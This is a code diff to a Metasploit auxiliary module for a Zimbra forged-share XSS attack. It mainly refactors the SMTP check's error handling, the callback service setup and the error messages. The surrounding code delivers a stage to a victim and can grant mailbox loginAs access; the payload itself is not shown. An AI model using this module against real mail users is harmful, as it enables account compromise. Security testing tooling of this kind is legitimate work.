@@ -91,21 +91,26 @@ class MetasploitModule < Msf::Auxiliary
     reason = option_error
     return Msf::Exploit::CheckCode::Unknown(reason) if reason
 
-    connect
-    return Msf::Exploit::CheckCode::Unknown('SMTP did not return a 220 banner') unless banner.to_s.start_with?('220')
-
-    Msf::Exploit::CheckCode::Unknown('SMTP is reachable; a stored-message browser test is needed to identify Zimbra forged-share XSS')
-  rescue IOError, Rex::SocketError, Errno::ECONNRESET, Errno::EPIPE, Timeout::Error, OpenSSL::SSL::SSLError => e
-    Msf::Exploit::CheckCode::Unknown("SMTP probe failed: #{e.message}")
-  ensure
-    begin
-      disconnect if connected?
-    rescue IOError, Rex::SocketError, Errno::ECONNRESET, Errno::EPIPE => e
-      vprint_status("SMTP connection closed before QUIT completed: #{e.message}")
+    cleanup_error = nil
+    result = begin
+      connect
+      if banner.to_s.start_with?('220')
+        Msf::Exploit::CheckCode::Unknown('SMTP is reachable; a stored-message browser test is needed to identify Zimbra forged-share XSS')
+      else
+        Msf::Exploit::CheckCode::Unknown('SMTP did not return a 220 banner')
+      end
+    rescue IOError, Rex::SocketError, SystemCallError, Timeout::Error, OpenSSL::SSL::SSLError => e
+      Msf::Exploit::CheckCode::Unknown("SMTP probe failed: #{e.message.dump}")
     ensure
-      Msf::Exploit::Remote::Tcp.instance_method(:disconnect).bind_call(self) if sock
-      @connected = false
+      begin
+        disconnect if connected? || sock
+      rescue IOError, Rex::SocketError, SystemCallError, Timeout::Error, OpenSSL::SSL::SSLError => e
+        cleanup_error = e
+      ensure
+        @connected = false
+      end
     end
+    cleanup_error ? Msf::Exploit::CheckCode::Unknown("SMTP cleanup failed: #{cleanup_error.message.dump}") : result
   end
 
   def run
@@ -117,7 +122,7 @@ class MetasploitModule < Msf::Auxiliary
       @callback_error = nil
       @callback_event = Rex::Sync::Event.new(false, false)
       @callback_mutex = Mutex.new
-      start_service
+      start_service('Uri' => { 'MaxRequestBodySize' => 0 })
       primer
       datastore['EXIT_ON_CALLBACK'] ? @callback_event.wait(nil) : service.wait
       fail_with(Failure::Unknown, "JavaScript executed, but recording its result failed (#{@callback_error.class})") if @callback_error
@@ -128,7 +133,7 @@ class MetasploitModule < Msf::Auxiliary
       deliver_stage(zimbra_xss_start)
       print_status("Waiting for the recipient to click Accept Share in #{client_name} and complete the mailbox operation")
       result = zimbra_xss_wait
-      fail_with(Failure::UnexpectedReply, result[:details]['message']) if result[:kind] == 'error'
+      fail_with(Failure::UnexpectedReply, "Browser reported #{result[:details]['message'].dump}") if result[:kind] == 'error'
 
       print_good("#{action.name} completed: #{result[:details].to_json}")
       print_warning('The loginAs grant remains; use zimbra_loginas_delegation ACTION REVOKE to remove it') if action.name == 'GRANT_LOGINAS'
